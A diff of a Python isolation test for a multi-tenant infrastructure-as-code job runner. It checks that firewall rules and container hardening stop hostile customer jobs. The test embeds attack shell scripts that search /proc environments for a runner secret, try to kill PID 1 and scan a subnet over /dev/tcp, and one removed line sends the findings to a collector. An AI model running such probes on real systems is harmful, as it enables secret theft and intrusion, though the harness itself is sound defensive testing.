@@ -66,9 +66,8 @@ fd1=$( (cat /proc/1/fd/0 >/dev/null 2>&1 && echo readable) || echo denied)
 kill1=$( (kill -9 1 2>/dev/null && echo killed) || echo denied)
 secret=$(cat /proc/[0-9]*/environ 2>/dev/null | tr '\0' '\n' | grep -c RUNNER_POOL_SECRET)
 report="phase=$PHASE uid=$(id -u) tokens=$(echo $toks | wc -w) runner_tokens=$runner finish=$finish job=$job plan=$plan nofinish=$nofinish env1=$env1 mem1=$mem1 fd1=$fd1 kill1=$kill1 pool_secret=$secret"
-exec 4<>/dev/tcp/COLLECTOR/9000 && printf '%s\n' "$report" >&4
 echo "ATTACK $report"
-'''.replace("COLLECTOR", COLLECTOR_IP)
+'''
 
 PROBE = r'''
 echo "PROBE uid=$(id -u)"
@@ -88,7 +87,7 @@ echo "PROBE tmp=$(ls /tmp/run | tr '\n' ',')"
 def build_image():
     R = Path("/tmp/bny-rootfs"); shutil.rmtree(R, ignore_errors=True)
     for d in ["bin", "usr/local/bin", "etc", "tmp", "app/apps/api"]: (R / d).mkdir(parents=True, exist_ok=True)
-    bins = [shutil.which(b) for b in ["bash", "cat", "ls", "id", "env", "sleep", "head", "tr", "grep", "timeout", "cut", "touch", "test", "base64", "sort", "wc", "awk", "kill"]]
+    bins = [shutil.which(b) for b in ["bash", "cat", "ls", "id", "env", "sleep", "head", "tr", "grep", "timeout", "cut", "touch", "test", "base64", "sort", "wc", "awk", "kill", "seq", "ln", "mv", "chmod", "setsid", "mkdir"]]
     for b in bins: shutil.copy(b, R / "bin")
     for b in ["node", "tofu"]: shutil.copy(shutil.which(b), R / "usr/local/bin")
     libs = set()
@@ -112,16 +111,17 @@ def jobs_left():
     return sh("docker", "ps", "-aq", "--filter", "label=bunyaad.role=job", check=False).stdout.strip()
 
 def cleanup():
-    for n in ("bny-test-api", "bny-test-collector"): sh("docker", "rm", "-f", n, check=False)
+    for n in ("bny-test-api", "bny-x-listen"): sh("docker", "rm", "-f", n, check=False)
     for c in sh("docker", "ps", "-aq", "--filter", "label=bunyaad.role", check=False).stdout.split(): sh("docker", "rm", "-f", c, check=False)
-    sh("docker", "network", "rm", NET_JOBS, check=False)
+    sh("docker", "network", "rm", NET_JOBS, "bny_test_plain", check=False)
     sh(FW, "--remove", check=False)
 
 def main():
     sh("npm", "run", "-s", "build", cwd=API_DIR)
     build_image(); cleanup()
     sh("psql", DB.replace("/bunyaad_iso", "/postgres"), "-qc", "DROP DATABASE IF EXISTS bunyaad_iso", "-c", "CREATE DATABASE bunyaad_iso")
-    sh("docker", "network", "create", "--subnet", SUBNET, "--ip-range", JOBS, "--gateway", GW, "-o", f"com.docker.network.bridge.name={BRIDGE}", NET_JOBS)
+    sh("docker", "network", "create", "--subnet", SUBNET, "--ip-range", JOBS, "--gateway", GW, "-o", f"com.docker.network.bridge.name={BRIDGE}",
+       "-o", "com.docker.network.bridge.enable_icc=false", NET_JOBS)
     host_listener = subprocess.Popen([sys.executable, "-m", "http.server", "18999", "--bind", "0.0.0.0"], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
     time.sleep(1)
     c1 = sh("docker", "run", "--rm", "--network", NET_JOBS, IMG, "bash", "-c", f"timeout 3 bash -c 'echo > /dev/tcp/{GW}/18999' && echo open || echo closed", check=False)
@@ -137,8 +137,6 @@ def main():
            "-v", f"{API_DIR}:/srv/api:ro", "-w", "/srv/api"] + (["--add-host", "host.docker.internal:host-gateway"] if TCP else ["-v", "/tmp/pg:/tmp/pg"])
     for k, v in env.items(): run += ["-e", f"{k}={v}"]
     sh(*run, IMG, "node", "dist/server.js")
-    sh("docker", "run", "-d", "--name", "bny-test-collector", "--network", NET_JOBS, "--ip", COLLECTOR_IP, IMG, "node", "-e",
-       "require('net').createServer(s=>s.on('data',d=>process.stdout.write('REPORT '+d))).listen(9000)")
     for _ in range(60):
         try:
             if api("GET", "/healthz")[0] == 200: break
@@ -182,7 +180,7 @@ def main():
     r = orch(1)
     ok("without the network policy the orchestrator claims nothing", r.stdout.strip().endswith("[false]") and A["get"](ra)["run"]["status"] == "queued", r.stdout + r.stderr[-400:])
     ok("the refusal names the missing policy", "network policy is not in place" in r.stderr, r.stderr[-400:])
-    fw = sh(FW, JOBS, SUBNET, BRIDGE, check=False)
+    fw = sh(FW, JOBS, SUBNET, BRIDGE, API_IP, "8080", check=False)
     ok("policy installs and verifies itself", fw.returncode == 0, fw.stdout + fw.stderr)
     orch(1); orch(1)                                                  # plan phase, then apply phase (dev auto-approves)
     ok("with the policy in place the queued run is claimed and completes", A["get"](ra)["run"]["status"] == "succeeded", A["get"](ra)["run"])
@@ -208,10 +206,10 @@ def main():
     rb = B["new_run"]()
     orch(1)
     st = B["get"](rb)["run"]
-    col = sh("docker", "logs", "bny-test-collector", check=False).stdout
-    lines = [l for l in col.splitlines() if "phase=plan-provider" in l]
-    ok("malicious provider ran during plan (the attack is real)", bool(lines), col[-500:] + str(B["get"](rb)["logs"][-5:]))
-    a = dict(re.findall(r"(\w+)=(\S*)", lines[-1] if lines else ""))
+    blogs = "\n".join(l["line"] for l in B["get"](rb)["logs"])
+    m = re.search(r"ATTACK (phase=plan-provider[^\n]*)", blogs)
+    ok("malicious provider ran during plan (the attack is real)", bool(m), blogs[-600:])
+    a = dict(re.findall(r"(\w+)=(\S*)", m.group(1) if m else ""))
     ok("plan: provider runs as uid 1000", a.get("uid") == "1000", a)
     ok("plan: no runner-control token is readable anywhere", a.get("runner_tokens") == "0", a)
     ok("plan: every credential it found is refused by /api/runner/finish, /job and /plan",
@@ -231,9 +229,8 @@ def main():
     ok("sole admin approves the exact plan", ap[0] == 200, ap)
     orch(1)
     st = C["get"](rc)["run"]; logs = "\n".join(l["line"] for l in C["get"](rc)["logs"])
-    col = [l for l in sh("docker", "logs", "bny-test-collector", check=False).stdout.splitlines() if "phase=apply-provisioner" in l]
     m = re.search(r"ATTACK (phase=apply-provisioner [^\n]*)", logs)
-    a = dict(re.findall(r"(\w+)=(\S*)", col[-1] if col else (m.group(1) if m else "")))
+    a = dict(re.findall(r"(\w+)=(\S*)", m.group(1) if m else ""))
     ok("malicious provisioner ran during apply", a.get("phase") == "apply-provisioner", logs[-600:])
     ok("apply: no runner-control token is readable anywhere", a.get("runner_tokens") == "0", a)
     ok("apply: credentials it can read (state, OIDC) are refused by the runner control API",
@@ -251,19 +248,86 @@ def main():
                             stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
     s1 = wait(A, rd, {"succeeded", "failed", "running"}, 20)
     ok("after a reboot (no rules yet) the queued run keeps waiting", s1 == "queued", s1)
-    sh(FW, JOBS, SUBNET, BRIDGE)
+    sh(FW, JOBS, SUBNET, BRIDGE, API_IP, "8080")
     s2 = wait(A, rd, {"succeeded", "failed"}, 90)
     ok("once the boot service reinstalls the policy, the waiting run completes", s2 == "succeeded", s2)
     sh(FW, "--remove"); time.sleep(5)
     rx = A["new_run"]("plan")
     s3 = wait(A, rx, {"succeeded", "failed", "running"}, 15)
     ok("rules removed at runtime: no new claims", s3 == "queued", s3)
-    sh(FW, JOBS, SUBNET, BRIDGE)
+    sh(FW, JOBS, SUBNET, BRIDGE, API_IP, "8080")
     ok("and claims resume when the rules are back", wait(A, rx, {"succeeded", "failed"}, 90) == "succeeded")
     proc.send_signal(signal.SIGTERM)
     try: out = proc.communicate(timeout=60)[0]
     except subprocess.TimeoutExpired: proc.kill(); out = proc.communicate()[0]
     ok("orchestrator logged why it refused to claim", "network policy is not in place" in out, out[-400:])
+
+    # 7. cross-run: two customers' jobs at the same time; B listens, A attacks
+    LISTEN = heredoc("node -e \"require('net').createServer(s=>s.end('B')).listen(9999)\" >/dev/null 2>&1 </dev/null &\nsleep 25\n", "x")
+    SCAN = r'''
+sleep 4; open=0
+for b in 128 158 188 218 248; do for i in $(seq $b $((b+29))); do [ $i -le 254 ] && (timeout 2 bash -c "echo > /dev/tcp/172.31.250.$i/9999" 2>/dev/null && echo hit > hit.$i) & done; wait; done
+open=$(ls | grep -c '^hit\.')
+api=$(timeout 3 bash -c 'echo > /dev/tcp/api/8080' 2>/dev/null && echo open || echo closed)
+api22=$(timeout 3 bash -c 'echo > /dev/tcp/api/22' 2>/dev/null && echo open || echo closed)
+dnsapi=$(node -e "require('dns').lookup('api',e=>console.log(e?'fail':'ok'))")
+dnspub=$(node -e "require('dns').lookup('registry.opentofu.org',e=>console.log(e?'fail':'ok'))")
+reg=$(timeout 5 bash -c 'echo > /dev/tcp/registry.opentofu.org/443' 2>/dev/null && echo open || echo closed)
+v6=$(cat /proc/net/if_inet6 2>/dev/null | wc -l)
+echo "XRUN open=$open api=$api api22=$api22 dnsapi=$dnsapi dnspub=$dnspub registry=$reg ipv6_addrs=$v6"
+'''
+    D = tenant("isod", {"main.tf": LISTEN}); E = tenant("isoe", {"main.tf": heredoc(SCAN, "x")})
+    rdl, rex = D["new_run"](), E["new_run"]()
+    orch(2); orch(2)
+    elog = "\n".join(l["line"] for l in E["get"](rex)["logs"])
+    xm = re.search(r"XRUN (open=\d[^\n]*)", elog); x = dict(re.findall(r"(\w+)=(\S*)", xm.group(1) if xm else ""))
+    ok("cross-run: both customers' jobs ran at the same time", D["get"](rdl)["run"]["status"] == "succeeded" and E["get"](rex)["run"]["status"] == "succeeded",
+       (D["get"](rdl)["run"]["status"], E["get"](rex)["run"]["status"], elog[-400:]))
+    ok("cross-run: job A cannot reach a listener in job B (IPv4, whole job range scanned)", x.get("open") == "0", x)
+    ok("cross-run: job A still reaches the API on its port", x.get("api") == "open", x)
+    ok("cross-run: no other API port is reachable", x.get("api22") == "closed", x)
+    ok("cross-run: DNS works for the API name", x.get("dnsapi") == "ok", x)
+    ok("cross-run: no IPv6 address inside a job (no link-local path to neighbours)", x.get("ipv6_addrs") == "0", x)
+    if os.environ.get("ISO_EXPECT_INTERNET") == "1":
+        ok("cross-run: public DNS and the provider registry are reachable", x.get("dnspub") == "ok" and x.get("registry") == "open", x)
+    else: print(f"INFO public DNS / registry from a job here: {x.get('dnspub')} / {x.get('registry')} (CI checks them)")
+    sh("docker", "network", "create", "bny_test_plain")
+    sh("docker", "run", "-d", "--name", "bny-x-listen", "--network", "bny_test_plain", IMG, "node", "-e", "require('net').createServer(s=>s.end()).listen(9999)")
+    lip = sh("docker", "inspect", "-f", "{{range .NetworkSettings.Networks}}{{.IPAddress}}{{end}}", "bny-x-listen").stdout.strip()
+    c3 = sh("docker", "run", "--rm", "--network", "bny_test_plain", IMG, "bash", "-c", f"timeout 3 bash -c 'echo > /dev/tcp/{lip}/9999' && echo open || echo closed", check=False)
+    ok("control: on an ordinary Docker network one job reaches another", c3.stdout.strip() == "open", c3.stdout + c3.stderr)
+    sh("docker", "rm", "-f", "bny-x-listen"); sh("docker", "network", "rm", "bny_test_plain")
+    # a partial policy (the job-to-job rule deleted) must stop all claims, not silently allow cross-run traffic
+    # (job-to-job is blocked twice: our rules answer "prohibited"; icc=false silently drops. Remove ours.)
+    # an operator rule that lets jobs talk to each other (put in front of everything)
+    sh("iptables", "-I", "DOCKER-USER", "-s", JOBS, "-d", JOBS, "-j", "ACCEPT")
+    rq = A["new_run"]("plan"); r = orch(1)
+    sh("iptables", "-D", "DOCKER-USER", "-s", JOBS, "-d", JOBS, "-j", "ACCEPT")
+    ok("policy changed (job-to-job allowed by a new rule): nothing is claimed", r.stdout.strip().endswith("[false]") and A["get"](rq)["run"]["status"] == "queued", r.stdout + r.stderr[-300:])
+    ok("the refusal names the cross-run gap", "peer-job" in r.stderr, r.stderr[-400:])
+    sh(FW, JOBS, SUBNET, BRIDGE, API_IP, "8080")
+    jump = [l for l in sh("iptables", "-S", "DOCKER-USER").stdout.splitlines() if f"-s {JOBS}" in l and "BUNYAAD-JOBS" in l][0]
+    sh("iptables", *jump.replace("-A ", "-D ", 1).split())
+    r = orch(1)
+    ok("policy changed (job chain unhooked): nothing is claimed", r.stdout.strip().endswith("[false]") and A["get"](rq)["run"]["status"] == "queued", r.stdout + r.stderr[-300:])
+    ok("and the refusal names what is no longer blocked", "metadata" in r.stderr or "private" in r.stderr, r.stderr[-300:])
+    sh(FW, JOBS, SUBNET, BRIDGE, API_IP, "8080"); orch(1)
+    ok("with the full policy back the run proceeds", A["get"](rq)["run"]["status"] == "succeeded", A["get"](rq)["run"]["status"])
+
+    # 8. cleanup and file handling inside a real job container
+    cp = sh("docker", "run", "--rm", "--init", "--user", "0:0", "--read-only", "--tmpfs", "/tmp:rw,exec,size=128m,mode=1777",
+            "--cap-drop", "ALL", "--cap-add", "CHOWN", "--cap-add", "SETUID", "--cap-add", "SETGID", "--cap-add", "KILL",
+            "--security-opt", "no-new-privileges:true", "-v", f"{ROOT}/tests/support/cleanup_probe.mjs:/probe.mjs:ro", IMG, "node", "/probe.mjs", check=False)
+    try: c = json.loads(cp.stdout.strip().splitlines()[-1])
+    except Exception: c = {"error": cp.stdout + cp.stderr}
+    ok("cleanup: lingering customer processes (setsid, double fork) are all stopped before files are read", c.get("before", 0) >= 3 and c.get("stopped") is True and c.get("after") == 0, c)
+    ok("file: the honest plan file is read", c.get("ok") == "read:honest", c)
+    ok("file: a symlink (to the agent's /proc entry) is refused", str(c.get("link", "")).startswith("refused:") and "symbolic" in c["link"], c)
+    ok("file: a hard-linked file is refused", "hard links" in str(c.get("hard")), c)
+    ok("file: an oversized file is refused", "too large" in str(c.get("big")), c)
+    ok("file: an unreadable (mode 000) file is refused", str(c.get("locked", "")).startswith("refused:"), c)
+    ok("file: a file not owned by the customer user is refused", "owner" in str(c.get("root")), c)
+    ok("file: a file a background process kept replacing with a symlink is refused or honest, never followed", c.get("swap") in ("read:y",) or "symbolic" in str(c.get("swap")), c)
 
     # 6. timeout
     hang = {"main.tf": 'resource "terraform_data" "hang" {\n  provisioner "local-exec" {\n    command = "sleep 600"\n  }\n}\n'}
